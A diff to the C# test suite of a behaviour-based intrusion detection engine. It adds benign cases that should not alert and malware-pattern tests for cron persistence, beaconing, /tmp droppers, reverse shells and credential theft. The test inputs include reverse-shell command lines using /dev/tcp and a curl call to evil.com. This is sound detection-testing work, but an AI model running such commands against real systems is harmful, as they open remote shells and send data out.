@@ -199,7 +199,7 @@ SherrifOptions EngineOptions() => new()
             MinMatches = 1,
             Conditions = new List<Condition>
             {
-                new() { Type = EventType.Process, Uid = 1000 }
+                new() { Type = EventType.Process, Uid = "1000" }
             }
         }
     }
@@ -871,6 +871,56 @@ var sshdOutboundEvent = new NetEvent(1015, "10.0.0.1:22", "192.0.2.44", 22, "EST
 var sshdOutboundAlerts = lgEngine.Process(sshdOutboundEvent, DateTime.UtcNow);
 Check("known-good: legitimate sshd outbound does not fire tmp-dropper", sshdOutboundAlerts.Count == 0);
 
+// L16: legitimate HTTPS to a well-known CDN (should NOT fire any rule)
+var cdnEvent = new NetEvent(1016, "10.0.0.1:443", "151.101.1.140", 443, "ESTABLISHED", DateTime.UtcNow);
+var cdnAlerts = lgEngine.Process(cdnEvent, DateTime.UtcNow);
+Check("known-good: legitimate CDN outbound does not fire any rule", cdnAlerts.Count == 0);
+
+// L17: legitimate DNS resolver (should NOT fire any rule)
+var dnsEvent = new NetEvent(1017, "10.0.0.1:53", "1.1.1.1", 53, "ESTABLISHED", DateTime.UtcNow);
+var dnsAlerts = lgEngine.Process(dnsEvent, DateTime.UtcNow);
+Check("known-good: legitimate DNS does not fire any rule", dnsAlerts.Count == 0);
+
+// L18: legitimate HTTP to a well-known site (should NOT fire any rule)
+var httpEvent = new NetEvent(1018, "10.0.0.1:80", "93.184.216.34", 80, "ESTABLISHED", DateTime.UtcNow);
+var httpAlerts = lgEngine.Process(httpEvent, DateTime.UtcNow);
+Check("known-good: legitimate HTTP outbound does not fire any rule", httpAlerts.Count == 0);
+
+// L19: legitimate process from /usr/bin (should NOT fire any rule even as uid=1000)
+var usrBinEvent = new ProcessEvent(1019, 1, "init", "python3", "/usr/bin/python3", "/home/user", 1000, "python3 script.py", DateTime.UtcNow);
+var usrBinAlerts = lgEngine.Process(usrBinEvent, DateTime.UtcNow);
+Check("known-good: legitimate /usr/bin process does not fire any rule", usrBinAlerts.Count == 0);
+
+// L20: legitimate process from /home (should NOT fire any rule even as uid=1000)
+var homeEvent = new ProcessEvent(1020, 1, "init", "node", "/usr/bin/node", "/home/user", 1000, "node app.js", DateTime.UtcNow);
+var homeAlerts = lgEngine.Process(homeEvent, DateTime.UtcNow);
+Check("known-good: legitimate /home process does not fire any rule", homeAlerts.Count == 0);
+
+// L21: legitimate bash spawned by a user (not cron) — should NOT fire any rule
+var userBashEvent = new ProcessEvent(1021, 1019, "python3", "bash", "/bin/bash", "/home/user", 1000, "bash -c 'echo hello'", DateTime.UtcNow);
+var userBashAlerts = lgEngine.Process(userBashEvent, DateTime.UtcNow);
+Check("known-good: bash spawned by user does not fire any rule", userBashAlerts.Count == 0);
+
+// L22: legitimate file write to /etc/hostname (should NOT fire any rule)
+var hostnameEvent = new FileEvent("/etc/hostname", "MODIFY", 1022, 0);
+var hostnameAlerts = lgEngine.Process(hostnameEvent, DateTime.UtcNow);
+Check("known-good: /etc/hostname write does not fire any rule", hostnameAlerts.Count == 0);
+
+// L23: legitimate file write to /var/log (should NOT fire any rule)
+var logEvent = new FileEvent("/var/log/syslog", "MODIFY", 1023, 0);
+var logAlerts = lgEngine.Process(logEvent, DateTime.UtcNow);
+Check("known-good: /var/log write does not fire any rule", logAlerts.Count == 0);
+
+// L24: legitimate process from /opt (should NOT fire any rule even as uid=1000)
+var optEvent = new ProcessEvent(1024, 1, "init", "java", "/opt/java/bin/java", "/opt/java", 1000, "java -jar app.jar", DateTime.UtcNow);
+var optAlerts = lgEngine.Process(optEvent, DateTime.UtcNow);
+Check("known-good: legitimate /opt process does not fire any rule", optAlerts.Count == 0);
+
+// L25: legitimate process from /usr/local/bin (should NOT fire any rule)
+var localBinEvent = new ProcessEvent(1025, 1, "init", "bash", "/usr/local/bin/bash", "/usr/local/bin", 0, "bash -c 'echo test'", DateTime.UtcNow);
+var localBinAlerts = lgEngine.Process(localBinEvent, DateTime.UtcNow);
+Check("known-good: /usr/local/bin bash does not fire any rule", localBinAlerts.Count == 0);
+
 // ---------------------------------------------------------------------------
 // Part M: known malware patterns — these SHOULD trigger appropriate rules.
 // Tests detection coverage against real-world attack behaviors.
@@ -987,20 +1037,103 @@ var m0 = DateTime.UtcNow;
     Check("malware M7: script + net fires tmp-dropper", scriptNetAlerts.Any(a => a.RuleName == "tmp-dropper"));
 }
 
-// M8: suspicious outbound connection from /tmp
+// M8: suspicious outbound connection from /tmp (process + C2 net within window)
 {
     var engine = new BehaviorEngine(MalwareOptions());
-    var outboundEvent = new NetEvent(2009, "10.0.0.5:41000", "203.0.113.9", 8080, "SYN-SENT", m0);
-    var outboundAlerts = engine.Process(outboundEvent, m0);
+    var procEvent = new ProcessEvent(2009, 1, "init", "dropper", "/tmp/dropper", "/tmp", 1000, "/tmp/dropper", m0);
+    engine.Process(procEvent, m0);
+    var outboundEvent = new NetEvent(2009, "10.0.0.5:41000", "203.0.113.9", 8080, "SYN-SENT", m0.AddSeconds(1));
+    var outboundAlerts = engine.Process(outboundEvent, m0.AddSeconds(1));
     Check("malware M8: outbound from /tmp fires tmp-dropper", outboundAlerts.Any(a => a.RuleName == "tmp-dropper"));
 }
 
-// M9: outbound connection from a non-quarantine path fires outbound-from-quarantine
+// M9: /tmp-resident process opening an outbound connection fires outbound-from-quarantine
 {
     var engine = new BehaviorEngine(MalwareOptions());
-    var m9Event = new NetEvent(2010, "10.0.0.2:443", "93.184.216.34", 443, "ESTABLISHED", m0);
-    var m9Alerts = engine.Process(m9Event, m0);
-    Check("malware M9: outbound from a non-quarantine path fires outbound-from-quarantine", m9Alerts.Any(a => a.RuleName == "outbound-from-quarantine"));
+    var procEvent = new ProcessEvent(2010, 1, "init", "stager", "/tmp/stager", "/tmp", 1000, "/tmp/stager", m0);
+    engine.Process(procEvent, m0);
+    var m9Event = new NetEvent(2010, "10.0.0.2:443", "93.184.216.34", 443, "ESTABLISHED", m0.AddSeconds(1));
+    var m9Alerts = engine.Process(m9Event, m0.AddSeconds(1));
+    Check("malware M9: /tmp-resident process + outbound fires outbound-from-quarantine", m9Alerts.Any(a => a.RuleName == "outbound-from-quarantine"));
+}
+
+// M10: cron persistence — a cron file created should fire cron-persistence
+{
+    var engine = new BehaviorEngine(MalwareOptions());
+    var cronFileEvent = new FileEvent("/etc/cron.d/malware", "CREATE", 2011, 1000);
+    var cronFileAlerts = engine.Process(cronFileEvent, m0);
+    Check("malware M10: cron file creation fires cron-persistence", cronFileAlerts.Any(a => a.RuleName == "cron-persistence"));
+    Check("malware M10: cron-persistence has Quarantine severity", cronFileAlerts.Any(a => a.RuleName == "cron-persistence" && a.Severity == Severity.Quarantine));
+}
+
+// M11: cron persistence — a cron file modified should fire cron-persistence
+{
+    var engine = new BehaviorEngine(MalwareOptions());
+    var cronModEvent = new FileEvent("/etc/crontab", "MODIFY", 2012, 1000);
+    var cronModAlerts = engine.Process(cronModEvent, m0);
+    Check("malware M11: cron file modification fires cron-persistence", cronModAlerts.Any(a => a.RuleName == "cron-persistence"));
+}
+
+// M12: beaconing — repeated connections to C2 port 7777 should fire beacon
+{
+    var engine = new BehaviorEngine(MalwareOptions());
+    var b1 = new NetEvent(2013, "10.0.0.9:50000", "198.51.100.7", 7777, "SYN-SENT", m0);
+    engine.Process(b1, m0);
+    var b2 = new NetEvent(2013, "10.0.0.9:50001", "198.51.100.7", 7777, "SYN-SENT", m0.AddSeconds(5));
+    var b2Alerts = engine.Process(b2, m0.AddSeconds(5));
+    Check("malware M12: repeated C2 connections fire beacon", b2Alerts.Any(a => a.RuleName == "beacon"));
+}
+
+// M13: dropper — process from /tmp with network to C2 IP should fire tmp-dropper
+{
+    var engine = new BehaviorEngine(MalwareOptions());
+    var procEvent = new ProcessEvent(2014, 1, "init", "miner", "/tmp/miner", "/tmp", 1000, "/tmp/miner --stratum", m0);
+    engine.Process(procEvent, m0);
+    var netEvent = new NetEvent(2014, "10.0.0.5:41000", "203.0.113.9", 7777, "SYN-SENT", m0.AddSeconds(1));
+    var netAlerts = engine.Process(netEvent, m0.AddSeconds(1));
+    Check("malware M13: miner from /tmp + C2 net fires tmp-dropper", netAlerts.Any(a => a.RuleName == "tmp-dropper"));
+}
+
+// M14: reverse shell — bash from /tmp with /dev/tcp should fire shell-spawn
+{
+    var engine = new BehaviorEngine(MalwareOptions());
+    var revshellEvent = new ProcessEvent(2015, 1, "init", "bash", "/tmp/revshell", "/tmp", 1000, "bash -i >& /dev/tcp/10.0.0.5/4444 0>&1", m0);
+    var revshellAlerts = engine.Process(revshellEvent, m0);
+    Check("malware M14: reverse shell from /tmp fires shell-spawn", revshellAlerts.Any(a => a.RuleName == "shell-spawn"));
+}
+
+// M15: credential theft — curl from /tmp to suspicious endpoint should fire shell-spawn
+{
+    var engine = new BehaviorEngine(MalwareOptions());
+    var curlEvent = new ProcessEvent(2016, 1, "init", "curl", "/usr/bin/curl", "/tmp", 1000, "curl -s http://evil.com/creds", m0);
+    var curlAlerts = engine.Process(curlEvent, m0);
+    Check("malware M15: curl from /tmp fires shell-spawn", curlAlerts.Any(a => a.RuleName == "shell-spawn"));
+}
+
+// M16: privilege escalation — process from /tmp as uid=1000 should fire non-root-only
+{
+    var engine = new BehaviorEngine(MalwareOptions());
+    var privEscEvent = new ProcessEvent(2017, 1, "init", "python3", "/tmp/exploit.py", "/tmp", 1000, "python3 exploit.py", m0);
+    var privEscAlerts = engine.Process(privEscEvent, m0);
+    Check("malware M16: non-root process from /tmp fires non-root-only", privEscAlerts.Any(a => a.RuleName == "non-root-only"));
+}
+
+// M17: cron persistence — bash spawned by cron should fire cron-child
+{
+    var engine = new BehaviorEngine(MalwareOptions());
+    var cronBashEvent = new ProcessEvent(2018, 44, "cron", "bash", "/bin/bash", "/tmp", 1000, "bash /tmp/malware.sh", m0);
+    var cronBashAlerts = engine.Process(cronBashEvent, m0);
+    Check("malware M17: bash spawned by cron fires cron-child", cronBashAlerts.Any(a => a.RuleName == "cron-child"));
+}
+
+// M18: dropper — process from /tmp with network to C2 port 4444 should fire tmp-dropper
+{
+    var engine = new BehaviorEngine(MalwareOptions());
+    var procEvent = new ProcessEvent(2019, 1, "init", "revshell", "/tmp/revshell", "/tmp", 1000, "bash -i >& /dev/tcp/10.0.0.5/4444 0>&1", m0);
+    engine.Process(procEvent, m0);
+    var netEvent = new NetEvent(2019, "10.0.0.5:4444", "10.0.0.5", 4444, "SYN-SENT", m0.AddSeconds(1));
+    var netAlerts = engine.Process(netEvent, m0.AddSeconds(1));
+    Check("malware M18: reverse shell + C2 net fires tmp-dropper", netAlerts.Any(a => a.RuleName == "tmp-dropper"));
 }
 
 // ---------------------------------------------------------------------------
